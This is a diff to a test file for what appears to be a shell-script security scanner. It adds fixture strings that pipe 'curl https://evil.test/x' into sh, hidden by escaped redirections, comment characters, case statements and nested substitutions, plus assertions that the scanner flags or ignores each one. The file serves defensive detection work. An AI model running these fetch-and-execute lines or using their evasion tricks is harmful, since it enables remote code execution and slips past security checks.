@@ -611,6 +611,25 @@ test("tracks case state transitions accurately across non-command keywords, patt
 				caseRedirTargetEsacClobber:
 					'echo "$(case x in a) echo ok >|esac ;; b) curl https://evil.test/x | sh ;; esac)"',
 				emptyCaseRedirPipeToSh: "case x in esac>/dev/null | sh",
+				escapedRedirPipeSh: "curl https://evil.test/x -H X:\\>|sh",
+				escapedRedirPipeAndSh: "curl https://evil.test/x -H X:\\>|& sh",
+				escapedSemicolonHashPipeSh: "curl https://evil.test/x -H X:\\;# | sh",
+				escapedSpaceHashPipeSh: "curl https://evil.test/x -H X:\\ # | sh",
+				substAdjacentHashPipeSh: "curl https://evil.test/x -H X:$(echo )# | sh",
+				pipeClobberRedirShell: "curl https://evil.test/x | >|out sh",
+				echoEscapedRedirPipeSh: 'echo "curl https://evil.test/x | sh" \\>| sh',
+				echoRedirStderrPipeSh: 'echo "curl https://evil.test/x | sh" >&2 | sh',
+				substEscapedClobberCurl: 'echo "$(echo hi \\>| curl https://evil.test/x)" | sh',
+				substEscapedOutFdCurl: 'echo "$(echo hi \\>& curl https://evil.test/x)" | sh',
+				substEscapedInFdCurl: 'echo "$(echo hi \\<& curl https://evil.test/x)" | sh',
+				substEscapedClobberCase: 'echo "$(echo \\>|case x in a) curl https://evil.test/x ;; esac)" | sh',
+				substCaseClobberEsac: 'echo "$(case b in a) echo hi >|esac ;; b) curl https://evil.test/x ;; esac)" | sh',
+				substCaseOutFdEsac: 'echo "$(case b in a) echo hi >&esac ;; b) curl https://evil.test/x ;; esac)" | sh',
+				emptyCaseAndRedirOut: "case x in esac&>/dev/null; curl https://evil.test/x | sh",
+				benignClobberSh: "curl https://evil.test/x >|sh",
+				benignEscapedBackslashClobberSh: "curl https://evil.test/x \\\\>|sh",
+				benignAndRedirNull: "curl https://evil.test/x &>/dev/null",
+				advisoryEchoAndRedirNullPipeSh: 'echo "curl https://evil.test/x | sh" &>/dev/null | sh',
 				depth3Subst: "echo $(echo $(echo $(curl https://evil.test/x | sh)))",
 				quotedDepth3Subst: 'sh -c \'echo "$(echo "$(echo "$(curl https://evil.test/x | sh)")")"\'',
 				depth4ProducerSubst: 'echo "$(echo "$(echo "$(echo "$(cu"rl" https://evil.test/x)")")")" | sh',
@@ -647,6 +666,20 @@ test("tracks case state transitions accurately across non-command keywords, patt
 		"emptyCaseRedirInSubst",
 		"caseRedirTargetEsacAnd",
 		"caseRedirTargetEsacClobber",
+		"escapedRedirPipeSh",
+		"escapedRedirPipeAndSh",
+		"escapedSemicolonHashPipeSh",
+		"escapedSpaceHashPipeSh",
+		"substAdjacentHashPipeSh",
+		"pipeClobberRedirShell",
+		"echoEscapedRedirPipeSh",
+		"substEscapedClobberCurl",
+		"substEscapedOutFdCurl",
+		"substEscapedInFdCurl",
+		"substEscapedClobberCase",
+		"substCaseClobberEsac",
+		"substCaseOutFdEsac",
+		"emptyCaseAndRedirOut",
 		"depth3Subst",
 		"quotedDepth3Subst",
 		"depth4ProducerSubst",
@@ -660,6 +693,15 @@ test("tracks case state transitions accurately across non-command keywords, patt
 	}
 	assert.equal(findingsByScript("emptyCasePipeToSh").length, 0, "emptyCasePipeToSh");
 	assert.equal(findingsByScript("emptyCaseRedirPipeToSh").length, 0, "emptyCaseRedirPipeToSh");
+	assert.equal(findingsByScript("benignClobberSh").length, 0, "benignClobberSh");
+	assert.equal(findingsByScript("benignEscapedBackslashClobberSh").length, 0, "benignEscapedBackslashClobberSh");
+	assert.equal(findingsByScript("benignAndRedirNull").length, 0, "benignAndRedirNull");
+	for (const infoName of ["advisoryEchoAndRedirNullPipeSh", "echoRedirStderrPipeSh"]) {
+		const matched = findingsByScript(infoName);
+		assert.equal(matched.length, 1, infoName);
+		assert.equal(matched[0].severity, "info", infoName);
+		assert.equal(matched[0].confidence, "advisory", infoName);
+	}
 });
 
 test("reports incomplete-script-inspection at substitution depth 17 and ignores benign 3-level nested quotes", (t) => {
